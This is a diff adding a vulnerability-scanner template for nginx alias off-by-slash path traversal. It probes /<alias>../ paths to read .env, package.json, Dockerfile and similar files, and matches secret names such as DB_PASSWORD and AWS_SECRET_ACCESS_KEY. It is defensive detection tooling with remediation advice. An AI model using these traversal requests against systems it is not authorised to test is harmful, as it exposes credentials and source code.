@@ -1,0 +1,120 @@
+id: nginx-alias-traversal
+
+info:
+  name: Nginx Alias Traversal (Off-By-Slash) - Application File Exposure
+  author: pdneo
+  severity: high
+  description: |
+    An nginx "location /static { alias /app/static/; }" block without a trailing slash on the location lets /static../ resolve to the alias's parent directory, so files in the application root (.env, package.json, composer.json, manage.py, Gemfile, go.mod, Dockerfile) can be read. The template takes the asset directories the home page loads plus common alias names, keeps an alias only when /<alias>../ answers differently from a random /<name>../ control, and then requests application files through it, matching each file by its own structure.
+  impact: |
+    Anyone can read files outside the alias directory, such as environment files with database passwords and secret keys, dependency manifests and application source.
+  remediation: |
+    Give the location and the alias the same trailing slash ("location /static/ { alias /app/static/; }"), or use root instead of alias, and keep secrets and source code out of directories that nginx serves.
+  reference:
+    - https://i.blackhat.com/us-18/Wed-August-8/us-18-Orange-Tsai-Breaking-Parser-Logic-Take-Your-Path-Normalization-Off-And-Pop-0days-Out-2.pdf
+    - https://gixy.org/guides/path-traversal
+    - https://nginx.org/en/docs/http/ngx_http_core_module.html#alias
+    - https://hackerone.com/reports/1650273
+  metadata:
+    max-request: 10
+    vendor: f5
+    product: nginx
+    shodan-query: http.component:"nginx"
+  tags: nginx,traversal,alias,misconfig,exposure,lfi
+
+flow: |
+  http(1);
+  http(2);
+  let aliases = [];
+  for (let a of iterate(template["asset_dir"], ["static", "assets", "media", "uploads", "files", "public", "images", "js", "css", "dist"])) {
+    if (aliases.indexOf(a) < 0 && aliases.length < 13) {
+      aliases.push(a);
+    }
+  }
+  for (let a of aliases) {
+    set("alias", a);
+    http(3);
+    if (template["alias_status"] != template["control_status"] && http(4)) {
+      break;
+    }
+  }
+
+http:
+  - method: GET
+    path:
+      - "{{BaseURL}}/"
+
+    extractors:
+      - type: regex
+        name: asset_dir
+        part: body
+        group: 1
+        internal: true
+        regex:
+          - '(?i)(?:src|href)\s*=\s*["'']/([A-Za-z0-9_-]{2,32})/[^"''?#]+\.(?:js|mjs|css|png|jpe?g|gif|svg|webp|ico|woff2?)'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/{{randstr}}../"
+
+    extractors:
+      - type: dsl
+        name: control_status
+        internal: true
+        dsl:
+          - 'status_code'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/{{alias}}../"
+
+    extractors:
+      - type: dsl
+        name: alias_status
+        internal: true
+        dsl:
+          - 'status_code'
+
+  - method: GET
+    path:
+      - "{{BaseURL}}/{{alias}}../.env"
+      - "{{BaseURL}}/{{alias}}../package.json"
+      - "{{BaseURL}}/{{alias}}../composer.json"
+      - "{{BaseURL}}/{{alias}}../manage.py"
+      - "{{BaseURL}}/{{alias}}../Gemfile"
+      - "{{BaseURL}}/{{alias}}../go.mod"
+      - "{{BaseURL}}/{{alias}}../Dockerfile"
+
+    stop-at-first-match: true
+
+    matchers-condition: and
+    matchers:
+      - type: dsl
+        name: file
+        dsl:
+          - 'regex("(?m)^(?:APP_KEY|APP_SECRET|SECRET_KEY|DJANGO_SECRET_KEY|JWT_SECRET|DB_HOST|DB_PASSWORD|DB_USERNAME|DATABASE_URL|REDIS_URL|MAIL_PASSWORD|AWS_ACCESS_KEY_ID|AWS_SECRET_ACCESS_KEY)[ \\t]*=", body)'
+          - 'regex("^\\s*\\{", body) && regex("\"name\"\\s*:\\s*\"", body) && regex("\"(?:dependencies|devDependencies)\"\\s*:\\s*\\{", body)'
+          - 'regex("^\\s*\\{", body) && regex("\"require(?:-dev)?\"\\s*:\\s*\\{", body) && regex("\"(?:php|autoload|name)\"\\s*:", body)'
+          - 'contains(body, "DJANGO_SETTINGS_MODULE") && contains(body, "execute_from_command_line")'
+          - 'regex("(?m)^source\\s+[\"\\x27]https?://rubygems\\.org/?[\"\\x27]", body) && regex("(?m)^\\s*gem\\s+[\"\\x27]", body)'
+          - 'regex("(?m)^module\\s+\\S+", body) && regex("(?m)^go\\s+1\\.\\d+", body)'
+          - 'regex("(?mi)^FROM\\s+\\S+", body) && regex("(?mi)^(?:RUN|COPY|ADD|CMD|ENTRYPOINT|WORKDIR)\\s", body)'
+        condition: or
+
+      - type: word
+        part: body
+        negative: true
+        words:
+          - "<html"
+          - "<!doctype"
+        case-insensitive: true
+
+      - type: status
+        status:
+          - 200
+
+    extractors:
+      - type: dsl
+        name: alias
+        dsl:
+          - 'alias'
